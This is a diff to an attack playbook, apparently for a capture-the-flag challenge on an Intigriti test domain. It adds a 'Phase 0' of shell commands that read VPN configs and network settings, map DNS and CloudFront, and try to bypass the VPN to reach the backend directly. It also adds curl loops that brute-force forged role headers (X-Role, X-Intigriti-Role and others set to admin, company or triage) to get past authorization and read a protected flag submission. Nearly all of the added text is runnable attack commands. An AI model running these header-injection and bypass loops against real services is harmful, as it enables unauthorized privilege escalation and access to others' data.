@@ -24,7 +24,163 @@ flag string → local scratch ONLY.
 
 ---
 
-## PHASE 1 — Re-authenticate & BFF Intelligence (DO FIRST)
+## PHASE 0 — VPN Infrastructure Recon (DO BEFORE EVERYTHING ELSE)
+
+The VPN is the first thing that touches every request. We've been treating it
+as transparent, but it might BE the role assigner. If the VPN injects headers,
+routes by IP pool, or uses certificate-based role attributes, then no amount
+of OIDC/BFF manipulation will change our role.
+
+### Step 0A: Examine the VPN configuration
+
+```bash
+# Find the VPN config file
+find / -name "*.ovpn" -o -name "*.conf" -path "*/wireguard/*" -o -name "wg*.conf" 2>/dev/null
+find /etc/openvpn /etc/wireguard /home -name "*.ovpn" -o -name "*.conf" 2>/dev/null
+ls -la /etc/openvpn/ /etc/wireguard/ 2>/dev/null
+
+# Check running VPN process
+ps aux | grep -i 'vpn\|wireguard\|wg\|openvpn'
+systemctl status openvpn* wireguard* wg* 2>/dev/null
+
+# Get the VPN config contents — RECORD EVERYTHING
+# Look for: multiple "remote" lines, certificate CN/OU, push routes,
+# custom headers, auth plugins, management interface
+cat /etc/openvpn/*.ovpn /etc/openvpn/*.conf 2>/dev/null
+cat /etc/wireguard/*.conf 2>/dev/null
+
+# Check if there are multiple VPN profiles
+find / -name "*.ovpn" 2>/dev/null | while read f; do
+    echo "=== $f ==="
+    cat "$f"
+done
+```
+
+### Step 0B: Examine VPN-assigned network identity
+
+```bash
+# What IP did the VPN assign us?
+ip addr show
+ifconfig 2>/dev/null
+
+# What's our VPN interface?
+ip route | grep -i 'vpn\|tun\|wg\|ppp'
+
+# What DNS servers is the VPN pushing?
+cat /etc/resolv.conf
+resolvectl status 2>/dev/null
+
+# What routes does the VPN push? (reveals network topology)
+ip route show table all
+```
+
+### Step 0C: Check what the backend sees from us
+
+```bash
+# Hit a header-echo service to see what headers arrive at the backend
+# Use the app's own error pages or health endpoints that might echo headers
+
+# Check what CloudFront sees
+curl -sv https://app.pwn.intigriti.rocks/ 2>&1 | grep -i 'x-\|via:\|server:\|cf-\|cloudfront'
+
+# Check response headers for clues about VPN-injected identity
+curl -sv -H "X-Intigriti-Username: treyky" \
+  https://app.pwn.intigriti.rocks/api/core/researcher/user 2>&1 | head -50
+
+# Try accessing with and without X-Intigriti-Username to see if it's VPN-enforced
+curl -sv https://app.pwn.intigriti.rocks/api/core/researcher/user 2>&1 | head -30
+
+# Check if the VPN injects role headers by looking at error responses
+# A 403/401 response might echo back what role the server thinks we are
+curl -sv -H "X-Intigriti-Username: treyky" \
+  https://app.pwn.intigriti.rocks/api/core/company/submissions 2>&1 | head -50
+```
+
+### Step 0D: DNS and infrastructure mapping
+
+```bash
+# Does the domain resolve differently from inside the VPN?
+dig app.pwn.intigriti.rocks
+dig login.pwn.intigriti.rocks
+dig api.pwn.intigriti.rocks
+
+# Try to find the CloudFront distribution ID
+# CloudFront adds Via and X-Cache headers
+curl -sI -H "X-Intigriti-Username: treyky" https://app.pwn.intigriti.rocks/ | grep -i 'x-cache\|via\|x-amz\|server\|cloudfront\|x-cdn'
+
+# Check if there's a direct ALB or EKS endpoint
+# CloudFront distributions have d*.cloudfront.net URLs
+nslookup app.pwn.intigriti.rocks
+host app.pwn.intigriti.rocks
+
+# Check for other VPN-related DNS entries
+dig +short _vpn._tcp.pwn.intigriti.rocks SRV 2>/dev/null
+dig +short vpn.pwn.intigriti.rocks 2>/dev/null
+```
+
+### Step 0E: Try role-header injection
+
+```bash
+# If the VPN injects role headers, the backend trusts them.
+# Try injecting role headers ourselves — if the VPN doesn't strip them,
+# the backend might accept ours instead.
+
+for header_name in "X-Role" "X-User-Role" "X-Forwarded-Role" "X-Auth-Role" \
+  "X-Intigriti-Role" "X-Intigriti-UserRole" "X-Intigriti-AccountType" \
+  "X-Tenant-Role" "X-Account-Type" "Role" "X-Groups" "X-User-Groups" \
+  "X-Forwarded-Groups" "X-Original-URL" "X-Rewrite-URL"; do
+    for role_value in "company" "COMPANY" "triage" "TRIAGE" "admin" "support"; do
+        r=$(curl -s -o /dev/null -w "%{http_code}" \
+            -H "X-Intigriti-Username: treyky" \
+            -H "${header_name}: ${role_value}" \
+            "https://app.pwn.intigriti.rocks/api/core/submissions/FLAGPROJECT-MSH5B19R")
+        if [ "$r" != "403" ] && [ "$r" != "404" ]; then
+            echo "[${r}] ${header_name}: ${role_value}"
+        fi
+        sleep 1
+    done
+done
+
+# Also try with the company API path through BFF proxy
+for header_name in "X-Role" "X-User-Role" "X-Intigriti-Role" "X-Account-Type"; do
+    for role_value in "company" "COMPANY" "triage" "admin"; do
+        r=$(curl -s -o /dev/null -w "%{http_code}" \
+            -H "X-Intigriti-Username: treyky" \
+            -H "${header_name}: ${role_value}" \
+            -H "X-CSRF: 1" \
+            --cookie "__Host-Intigriti.Web.Researcher=FRESH_COOKIE" \
+            "https://app.pwn.intigriti.rocks/api/core/researcher/submissions/FLAGPROJECT-MSH5B19R")
+        if [ "$r" != "403" ]; then
+            echo "[${r}] ${header_name}: ${role_value} (with cookie)"
+        fi
+        sleep 1
+    done
+done
+```
+
+### Step 0F: Try bypassing VPN to reach backend directly
+
+```bash
+# If we find the CloudFront or ALB hostname, try hitting it directly
+# This would bypass any VPN-layer role injection
+
+# Look for backend IPs in response headers, error pages, CSP headers
+curl -s -H "X-Intigriti-Username: treyky" https://app.pwn.intigriti.rocks/ | grep -ioP '(https?://[^\s"<>]+|[\w-]+\.cloudfront\.net|[\w-]+\.elb\.amazonaws\.com|[\w-]+\.eks\.amazonaws\.com)'
+
+# Try the CloudFront default domain if we find it
+# curl -s -H "Host: app.pwn.intigriti.rocks" https://d1234abcdef.cloudfront.net/
+
+# Check if there are any other network paths
+traceroute -n app.pwn.intigriti.rocks 2>/dev/null | head -20
+```
+
+**KEY QUESTION TO ANSWER**: Does the VPN inject any headers that identify us
+as "researcher"? If yes, can we override them? Can we bypass the VPN entirely?
+Record the VPN config, assigned IP, DNS, and all response headers.
+
+---
+
+## PHASE 1 — Re-authenticate & BFF Intelligence (DO AFTER PHASE 0)
 
 ### Step 1A: Get fresh cookies
 
